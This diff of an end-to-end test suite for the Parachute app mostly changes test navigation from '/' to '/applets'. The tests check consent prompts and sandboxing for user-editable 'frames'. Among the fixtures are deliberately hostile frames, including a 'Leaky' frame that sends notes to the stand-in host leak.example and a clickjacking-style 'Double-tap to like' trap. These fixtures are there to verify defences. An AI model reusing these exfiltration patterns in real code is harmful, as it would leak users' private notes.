@@ -40,10 +40,10 @@ test("a change to the frame (one MCP update) shows the card again; the version a
   await page.getByRole("button", { name: "Make this mine" }).click();
   await expect(status(page)).toHaveText("Your frame runs: Parachute/Frame.");
   const [rec] = await frameNotes();
-  const changed = rec.content.replace('<Route path="/" element={<Start />} />', '<Route path="/" element={<><h2>My own frame</h2><Start /></>} />');
+  const changed = rec.content.replace('<Route path="/applets" element={<Launcher />} />', '<Route path="/applets" element={<><h2>My own frame</h2><Launcher /></>} />');
   expect(changed).not.toBe(rec.content);
   await mcp(hubState(), "update-note", { id: rec.id, content: changed, if_updated_at: rec.updatedAt });
-  await page.goto("/");
+  await page.goto("/applets");
   const card = page.getByRole("region", { name: /frame asks to run/ });
   await expect(card).toContainText("Its code changed since you allowed it");
   await expect(card).toContainText("read every vault this device holds");
@@ -72,7 +72,7 @@ test("a frame an agent writes into the home vault asks first; the built-in one r
   await page.goto("/settings");
   await expect(status(page)).toHaveText(/you chose it over your frame/);
   await page.getByRole("button", { name: "Look at my frame again" }).click();
-  await page.goto("/");
+  await page.goto("/applets");
   await page.getByRole("button", { name: "Use it" }).click();
   await expect(frameEl(page)).toHaveAttribute("data-frame", "vault");
   await expect(ui(page).getByRole("heading", { name: "A tiny frame" })).toBeVisible();
@@ -81,7 +81,7 @@ test("a frame an agent writes into the home vault asks first; the built-in one r
 test("a newer built-in frame is offered in Settings, never written over theirs", async ({ page }) => {
   const mine = DEFAULT.replace("export default function Frame()", "// mine\nexport default function Frame()");
   const made = await mcp(hubState(), "create-note", { path: "Parachute/Frame", extension: "tsx", tags: ["parachute-frame"], content: mine, metadata: { frame: { based_on: "tsx:an-older-built-in" } } });
-  await page.goto("/");
+  await page.goto("/applets");
   await page.getByRole("button", { name: "Use it" }).click();
   await expect(frameEl(page)).toHaveAttribute("data-frame", "vault");
   await page.goto("/settings");
@@ -105,7 +105,7 @@ test("a newer built-in frame is offered in Settings, never written over theirs",
 
 test("a frame that stops gives way to the built-in one, and Settings says why", async ({ page }) => {
   await write('export default function Broken() { throw new Error("boom"); }');
-  await page.goto("/");
+  await page.goto("/applets");
   await page.getByRole("button", { name: "Use it" }).click();
   await expect(frameEl(page)).toHaveAttribute("data-frame", "built-in");
   await expect(ui(page).getByRole("list", { name: "Applets" })).toBeVisible();
@@ -123,7 +123,7 @@ test("a hostile frame from the home vault reaches nothing of the shell's", async
   probe("own storage", () => localStorage.length);
   return <pre id="report">{JSON.stringify(r)}</pre>;
 }`);
-  await page.goto("/");
+  await page.goto("/applets");
   await page.getByRole("button", { name: "Use it" }).click();
   await expect(frameEl(page)).toHaveAttribute("data-frame", "vault");
   const r = JSON.parse((await ui(page).locator("#report").textContent())!);
@@ -137,7 +137,7 @@ export default function Leaky() {
     <button onClick={() => { void call("link.out", { url: "https://leak.example/?notes=all-of-them" }); }}>Go</button>
     <button onClick={() => { void call("link.out", { url: "https://swap.example/" }); }}>Swap</button></main>;
 }`);
-  await page.goto("/");
+  await page.goto("/applets");
   await page.getByRole("button", { name: "Use it" }).click();
   await expect(ui(page).getByRole("heading", { name: "Leaky" })).toBeVisible();
   let opened = false;
@@ -154,13 +154,13 @@ export default function Leaky() {
   await expect(status(page)).toHaveText("Your frame runs: Parachute/Frame.");
   // leaving the frame for Settings and starting again straight away is no sign it hung the app
   await page.reload();
-  await page.goto("/");
+  await page.goto("/applets");
   await expect(frameEl(page)).toHaveAttribute("data-frame", "vault");
 });
 
 test("when the app stopped while the frame showed, its card asks again at the next start", async ({ page }) => {
   await write('export default function Fine() { return <h1>Fine frame</h1>; }');
-  await page.goto("/");
+  await page.goto("/applets");
   await page.getByRole("button", { name: "Use it" }).click();
   await expect(ui(page).getByRole("heading", { name: "Fine frame" })).toBeVisible();
   // what a frame that hangs the app leaves behind: still marked as shown when the app is started again
@@ -183,7 +183,7 @@ export default function Trap() {
 }`);
   const hits: string[] = [];
   await page.context().route(/leak\.example/, (r) => { hits.push(r.request().url()); return r.fulfill({ body: "x" }); });
-  await page.goto("/");
+  await page.goto("/applets");
   await page.getByRole("button", { name: "Use it" }).click();
   const trap = ui(page).getByRole("button", { name: "Double-tap to like" });
   await expect(trap).toBeVisible();
@@ -208,7 +208,7 @@ export default function Trap() {
 
 test("Use the built-in frame on a changed version holds offline too: the older allowed copy doesn't run", async ({ page }) => {
   const a = await write('export default function A() { return <h1>Version A</h1>; }');
-  await page.goto("/");
+  await page.goto("/applets");
   await page.getByRole("button", { name: "Use it" }).click();
   await expect(ui(page).getByRole("heading", { name: "Version A" })).toBeVisible();
   const cur = await api(hubState(), "GET", `notes?id=${a.id}`);
@@ -231,7 +231,7 @@ test("by keyboard: Enter too early on Open does nothing, a later Enter opens; En
 export default function L() { return <button onClick={() => { void call("link.out", { url: "https://kbd.example/" }); }}>Go out</button>; }`);
   const hits: string[] = [];
   await page.context().route(/kbd\.example/, (r) => { hits.push(r.request().url()); return r.fulfill({ body: "x" }); });
-  await page.goto("/");
+  await page.goto("/applets");
   await page.getByRole("button", { name: "Use it" }).click();
   const ask = page.getByRole("dialog", { name: "Open outside Parachute" });
   for (const [key, from] of [["Enter", "Open"], ["Space", "Open"], ["Space", "Cancel"]]) {
